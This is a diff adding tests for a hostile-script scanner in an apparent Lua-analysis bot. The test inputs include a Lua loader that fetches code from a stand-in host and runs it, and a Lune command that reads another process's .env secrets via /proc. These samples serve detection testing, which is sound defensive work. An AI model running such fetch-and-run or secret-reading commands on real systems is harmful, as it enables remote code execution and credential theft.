@@ -184,3 +184,29 @@ test('a script that only mentions tokens stays clear', () => {
     assert.strictEqual(scanHostileSource(source).verdict, 'clear', source);
   }
 });
+
+// The scanner's job is to protect the host, not to refuse the files this bot exists
+// to read. A loader that fetches its body from a URL, or a Lune script that needs
+// `fs`, is reported and analysed — only an act on the host stops the job.
+test('a loader that fetches from a URL is reported and does not block', () => {
+  const { blocksJob } = require('../src/hostile-screen');
+  const source = 'local body = HttpGet("https://cdn.example.test/body.lua")\nloadstring(body)()';
+  const scan = scanHostileSource(source);
+  assert.strictEqual(scan.verdict, 'suspicious');
+  assert.strictEqual(scan.blocking, false);
+  assert.strictEqual(blocksJob(scan), false);
+  assert.ok(scan.findings.some(finding => finding.id === 'exfiltration'));
+});
+
+test('loading a host module is reported but not blocking; running a command is', () => {
+  const { blocksJob } = require('../src/hostile-screen');
+  const lune = scanHostileSource('local fs = require("@lune/fs")\nprint(#fs.readDir("."))');
+  assert.strictEqual(lune.verdict, 'suspicious');
+  assert.strictEqual(blocksJob(lune), false);
+  assert.ok(lune.findings.some(finding => finding.id === 'host-module'));
+
+  const act = scanHostileSource('local process = require("@lune/process")\nprocess.spawn("cat", {"/proc/1/cwd/.env"})');
+  assert.strictEqual(act.verdict, 'hostile');
+  assert.strictEqual(blocksJob(act), true);
+  assert.ok(act.findings.some(finding => finding.id === 'shell-escape'));
+});
